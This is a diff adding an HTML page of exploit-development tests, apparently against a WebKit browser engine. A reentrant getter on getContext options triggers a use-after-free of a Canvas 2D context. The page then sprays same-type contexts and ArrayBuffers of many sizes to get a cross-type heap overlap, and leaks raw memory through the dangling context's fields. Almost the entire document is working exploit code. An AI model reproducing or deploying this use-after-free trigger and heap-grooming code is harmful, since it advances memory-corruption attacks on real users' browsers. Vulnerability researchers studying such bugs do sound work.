@@ -1,0 +1,358 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S24B</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<h2>S24B: Cross-Type Relay — same-type first, then replace with AB</h2>
+<p style="color:#ff0">1. UAF + same-type spray (safe)</p>
+<p style="color:#ff0">2. Free spray context, replace with ArrayBuffer</p>
+<p style="color:#ff0">3. Read through dCtx — if AB overlaps, cross-type!</p>
+<button id="b1" onclick="testA()" style="font-size:22px;padding:10px 30px;background:#f00;color:#fff;border:none;margin:5px">A: Relay (single size scan)</button>
+<button id="b2" onclick="testB()" style="font-size:22px;padding:10px 30px;background:#f80;color:#fff;border:none;margin:5px">B: Multi-AB spray</button>
+<button id="b3" onclick="testC()" style="font-size:22px;padding:10px 30px;background:#ff0;color:#000;border:none;margin:5px">C: GC + AB relay</button>
+<button id="b4" onclick="testD()" style="font-size:22px;padding:10px 30px;background:#0f0;color:#000;border:none;margin:5px">D: Canvas size probe</button>
+<div id="s" style="font-size:11px;margin-top:10px;white-space:pre;max-height:65vh;overflow-y:auto"></div>
+<script>
+function L(s){
+  s=String(s).replace(/[\x00-\x1f]/g,function(c){return '\\x'+('0'+c.charCodeAt(0).toString(16)).slice(-2);});
+  try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}
+  document.getElementById("s").textContent+=s+"\n";
+}
+function hex32(v){return ("00000000"+(v>>>0).toString(16)).slice(-8);}
+function f64hex(v){
+  var buf=new ArrayBuffer(8);
+  new Float64Array(buf)[0]=v;
+  var u=new Uint32Array(buf);
+  return hex32(u[1])+hex32(u[0]);
+}
+
+// === A: Same-type spray, then try to replace ===
+function testA(){
+  L("=== S24B-A: Relay ===");
+
+  // Step 1: UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("A: no dCtx");return;}
+  L("A: UAF done");
+
+  // Step 2: Same-type spray
+  var sprayCtxs=[];
+  var sprayCanvases=[];
+  for(var i=0;i<20;i++){
+    var c=document.createElement("canvas");
+    c.width=64;c.height=64;
+    var ctx=c.getContext("2d");
+    ctx.lineWidth=9900+i;
+    sprayCtxs.push(ctx);
+    sprayCanvases.push(c);
+  }
+
+  var lw=dCtx.lineWidth;
+  if(lw<9900||lw>=9920){L("A: spray miss lw="+lw);return;}
+  var hitIdx=lw-9900;
+  L("A: HIT idx="+hitIdx+" lw="+lw);
+
+  // Step 3: Set marker on the overlapping context so we can detect replacement
+  sprayCtxs[hitIdx].lineWidth=77777.77777;
+  var check=dCtx.lineWidth;
+  L("A: marker check="+check+" (expect 77777.77777)");
+  if(check!==77777.77777){L("A: marker failed");return;}
+
+  // Step 4: Try to free the overlapping spray canvas
+  // Remove reference to the specific canvas and context
+  var hitCanvas=sprayCanvases[hitIdx];
+  var hitCtx=sprayCtxs[hitIdx];
+
+  // Null out references
+  sprayCanvases[hitIdx]=null;
+  sprayCtxs[hitIdx]=null;
+
+  // Detach from DOM (if attached)
+  // Also remove the canvas element entirely
+  hitCanvas.width=0;
+  hitCanvas.height=0;
+  // Try to trigger cleanup
+  hitCtx=null;
+  hitCanvas=null;
+
+  // Step 5: GC pressure
+  var junk=[];
+  for(var i=0;i<2000;i++){
+    junk.push(new ArrayBuffer(1024));
+  }
+  junk=null;
+  // More pressure
+  var junk2=[];
+  for(var i=0;i<2000;i++){
+    junk2.push({a:i, b:new Array(100)});
+  }
+  junk2=null;
+  L("A: GC pressure applied");
+
+  // Step 6: Check if lineWidth changed (freed + something else took over?)
+  try{
+    var lw2=dCtx.lineWidth;
+    L("A: after GC lw="+lw2+" hex="+f64hex(lw2));
+    if(lw2===77777.77777){
+      L("A: still our marker — context NOT freed yet");
+    }else if(lw2===0){
+      L("A: lw=0 — might be freed/zeroed!");
+    }else{
+      L("A: *** lw CHANGED to "+lw2+" — something happened! ***");
+    }
+  }catch(e){L("A: read after GC CRASHED: "+e.message);}
+
+  // Step 7: NOW spray ArrayBuffers of multiple sizes
+  var abGroups={};
+  var trySizes=[128,192,256,320,384,448,512,640,768,1024];
+  for(var si=0;si<trySizes.length;si++){
+    var sz=trySizes[si];
+    var arr=[];
+    for(var i=0;i<30;i++){
+      var ab=new ArrayBuffer(sz);
+      var v=new Float64Array(ab);
+      for(var j=0;j<v.length;j++) v[j]=sz*10000+i*100+j;
+      arr.push(ab);
+    }
+    abGroups[sz]=arr;
+  }
+  L("A: sprayed ABs of 10 sizes");
+
+  // Step 8: Read again
+  try{
+    var lw3=dCtx.lineWidth;
+    L("A: after AB spray lw="+lw3+" hex="+f64hex(lw3));
+    if(lw3!==77777.77777 && lw3!==1 && lw3!==0){
+      L("A: *** CHANGED! Possible cross-type! ***");
+      // Dump more fields
+      try{L("A: ml="+dCtx.miterLimit+" hex="+f64hex(dCtx.miterLimit));}catch(e){}
+      try{L("A: ga="+dCtx.globalAlpha+" hex="+f64hex(dCtx.globalAlpha));}catch(e){}
+      try{L("A: sb="+dCtx.shadowBlur+" hex="+f64hex(dCtx.shadowBlur));}catch(e){}
+    }
+  }catch(e){L("A: read after AB CRASHED: "+e.message);}
+
+  L("=== S24B-A DONE ===");
+}
+
+// === B: One UAF, massive multi-size AB spray ===
+function testB(){
+  L("=== S24B-B: Multi-AB spray ===");
+
+  // UAF
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("B: no dCtx");return;}
+
+  // Massive spray — try ALL sizes at once, 20 ABs per size
+  var allABs=[];
+  var sizes=[48,64,80,96,112,128,144,160,176,192,224,256,288,320,384,448,512,768,1024];
+  for(var si=0;si<sizes.length;si++){
+    var sz=sizes[si];
+    for(var i=0;i<20;i++){
+      var ab=new ArrayBuffer(sz);
+      var view=new Uint32Array(ab);
+      // Pattern: size in first uint32, index in second
+      view[0]=0xAB000000|sz;
+      if(view.length>1) view[1]=0xCD000000|i;
+      // Fill rest with markers
+      for(var j=2;j<view.length;j++) view[j]=0xEF000000|(sz<<8)|j;
+      allABs.push(ab);
+    }
+  }
+  L("B: sprayed "+allABs.length+" ABs across "+sizes.length+" sizes");
+
+  // Read through dCtx
+  try{
+    var lw=dCtx.lineWidth;
+    L("B: lw="+lw+" hex="+f64hex(lw));
+
+    // Check for our marker patterns
+    var buf=new ArrayBuffer(8);
+    new Float64Array(buf)[0]=lw;
+    var u=new Uint32Array(buf);
+    L("B: lw lo="+hex32(u[0])+" hi="+hex32(u[1]));
+
+    if((u[0]&0xFF000000)===0xAB000000 || (u[1]&0xFF000000)===0xAB000000){
+      var foundSize=(u[0]&0x00FFFFFF) || (u[1]&0x00FFFFFF);
+      L("B: *** CROSS-TYPE HIT! AB size="+foundSize+" ***");
+    }
+
+    // Read more fields
+    var fields=["miterLimit","globalAlpha","shadowBlur","shadowOffsetX","shadowOffsetY","lineDashOffset"];
+    for(var fi=0;fi<fields.length;fi++){
+      try{
+        var v=dCtx[fields[fi]];
+        new Float64Array(buf)[0]=v;
+        L("B: "+fields[fi]+"="+v+" lo="+hex32(u[0])+" hi="+hex32(u[1]));
+      }catch(e){L("B: "+fields[fi]+" ERR");}
+    }
+  }catch(e){L("B: READ CRASH: "+e.message);}
+
+  allABs=null;
+  L("=== S24B-B DONE ===");
+}
+
+// === C: GC-assisted relay ===
+function testC(){
+  L("=== S24B-C: GC + AB relay ===");
+
+  // Step 1: Allocate many Canvas2D contexts to warm up the size class freelist
+  var warmup=[];
+  for(var i=0;i<30;i++){
+    var c=document.createElement("canvas");c.width=1;c.height=1;
+    warmup.push({c:c, ctx:c.getContext("2d")});
+  }
+  L("C: warmed up 30 contexts");
+
+  // Step 2: Free them all — fills freelist with same-size-class slots
+  for(var i=0;i<warmup.length;i++){
+    warmup[i].ctx=null;
+    warmup[i].c.width=0;
+    warmup[i].c.height=0;
+    warmup[i].c=null;
+  }
+  warmup=null;
+  L("C: freed warmup contexts");
+
+  // Step 3: GC pressure
+  var tmp=[];
+  for(var i=0;i<5000;i++) tmp.push(new ArrayBuffer(256));
+  tmp=null;
+  L("C: GC pressure 1");
+
+  // Step 4: NOW do UAF — freed context goes into the warmed freelist
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("C: no dCtx");return;}
+  L("C: UAF done");
+
+  // Step 5: Spray ABs of likely sizes (the warmed freelist might have context-sized slots)
+  // But Gigacage DISABLED means AB backing stores use same bmalloc
+  var abs=[];
+  var trySizes=[128,160,192,224,256,288,320,352,384,416,448,480,512];
+  for(var si=0;si<trySizes.length;si++){
+    var sz=trySizes[si];
+    for(var i=0;i<40;i++){
+      var ab=new ArrayBuffer(sz);
+      var v=new Uint32Array(ab);
+      v[0]=0xCC000000|sz;
+      v[1]=0xDD000000|i;
+      for(var j=2;j<v.length;j++) v[j]=0xEE000000|(sz&0xFF)|(j<<8);
+      abs.push(ab);
+    }
+  }
+  L("C: sprayed "+abs.length+" ABs");
+
+  // Step 6: Read
+  try{
+    var lw=dCtx.lineWidth;
+    var buf=new ArrayBuffer(8);
+    new Float64Array(buf)[0]=lw;
+    var u=new Uint32Array(buf);
+    L("C: lw="+lw+" lo="+hex32(u[0])+" hi="+hex32(u[1]));
+
+    // Default lineWidth=1 → hex 3ff0000000000000
+    if(u[1]===0x3ff00000 && u[0]===0){
+      L("C: default lw=1 (no overlap)");
+    }else{
+      L("C: *** NON-DEFAULT lw! Check for markers ***");
+      if((u[0]&0xFF000000)===0xCC000000 || (u[1]&0xFF000000)===0xCC000000){
+        L("C: *** CROSS-TYPE HIT! ***");
+      }
+    }
+
+    // Try more
+    try{
+      var ml=dCtx.miterLimit;
+      new Float64Array(buf)[0]=ml;
+      L("C: ml="+ml+" lo="+hex32(u[0])+" hi="+hex32(u[1]));
+    }catch(e){}
+    try{
+      var ga=dCtx.globalAlpha;
+      new Float64Array(buf)[0]=ga;
+      L("C: ga="+ga+" lo="+hex32(u[0])+" hi="+hex32(u[1]));
+    }catch(e){}
+  }catch(e){L("C: CRASH: "+e.message);}
+
+  abs=null;
+  L("=== S24B-C DONE ===");
+}
+
+// === D: Determine context C++ object size ===
+function testD(){
+  L("=== S24B-D: Canvas context size probe ===");
+
+  // Create UAF + same-type spray to confirm it works
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+  var dCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+  try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+  if(!dCtx){L("D: no dCtx");return;}
+
+  // Same-type spray with DIFFERENT canvas sizes to see if size matters
+  var results=[];
+  var canvasSizes=[[1,1],[4,4],[16,16],[32,32],[64,64],[128,128],[256,256]];
+
+  for(var ci=0;ci<canvasSizes.length;ci++){
+    var w=canvasSizes[ci][0], h=canvasSizes[ci][1];
+
+    // Create new UAF for each test
+    if(ci>0){
+      canvas=document.createElement("canvas");
+      canvas.width=64;canvas.height=64;
+      dCtx=null;
+      opts={};
+      Object.defineProperty(opts,"alpha",{get:function(){dCtx=canvas.getContext("2d");return true;}});
+      try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+      if(!dCtx){L("D: UAF fail at "+w+"x"+h);continue;}
+    }
+
+    // Spray with canvases of size w x h
+    var ctxs=[];
+    for(var i=0;i<20;i++){
+      var c=document.createElement("canvas");
+      c.width=w;c.height=h;
+      var ctx=c.getContext("2d");
+      ctx.lineWidth=7000+ci*100+i;
+      ctxs.push(ctx);
+    }
+
+    try{
+      var lw=dCtx.lineWidth;
+      var base=7000+ci*100;
+      if(lw>=base && lw<base+20){
+        L("D: "+w+"x"+h+" HIT idx="+(lw-base)+" lw="+lw);
+        results.push({w:w,h:h,hit:true});
+      }else if(lw===1){
+        L("D: "+w+"x"+h+" MISS (default lw=1)");
+        results.push({w:w,h:h,hit:false});
+      }else{
+        L("D: "+w+"x"+h+" lw="+lw+" (unexpected)");
+        results.push({w:w,h:h,hit:false,lw:lw});
+      }
+    }catch(e){
+      L("D: "+w+"x"+h+" CRASH: "+e.message);
+      results.push({w:w,h:h,crash:true});
+    }
+  }
+
+  L("D: results: "+JSON.stringify(results));
+  L("=== S24B-D DONE ===");
+}
+</script>
+</body>
+</html>
